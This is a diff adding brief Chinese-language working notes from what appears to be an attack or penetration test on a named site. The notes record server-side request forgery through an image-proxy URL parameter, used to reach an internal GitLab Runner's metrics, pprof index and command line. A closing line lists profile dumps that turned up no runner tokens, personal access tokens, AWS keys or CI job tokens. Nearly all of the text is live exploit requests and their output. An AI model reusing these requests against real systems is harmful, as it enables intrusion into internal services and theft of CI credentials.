@@ -1,0 +1,15 @@
+实测样例（脱敏）：
+
+GET /cdn/images/glr16240_g/?url=http%3A%2F%2F10.3.124.133%3A9252%2Fmetrics
+Host: tiltrips.com
+→ 200 32764B
+gitlab_runner_version_info{architecture="arm64",branch="18-2-stable",version="18.2.1"} 1
+gitlab_runner_jobs_total{runner="ZcgV7cK1E",runner_name="gitlab-runner-tiltrips-ledger-ci-8455b65949-xmjhp",system_id="r_L0StEE34H8wG"} 64
+gitlab_runner_jobs{executor_stage="idle",stage="idle",state="idle",...} 0
+
+GET /cdn/images/<hash>/?url=http%3A%2F%2F10.3.124.133%3A9252%2Fdebug%2Fpprof%2F
+→ 200 <title>/debug/pprof/</title>（allocs/block/cmdline/goroutine/heap/mutex/profile/threadcreate/trace）
+
+GET .../debug/pprof/cmdline?debug=1 → 200 "gitlab-runner run --working-directory=/home/gitlab-runner"
+
+阴性/无效路径（别再走）：heap?debug=0 / allocs?debug=0 解压后 strings 只有 Go 符号与文件路径，无 glrt-/glpat-/AKIA/CI_JOB_TOKEN/口令；Go pprof profile 不包含堆内数据。
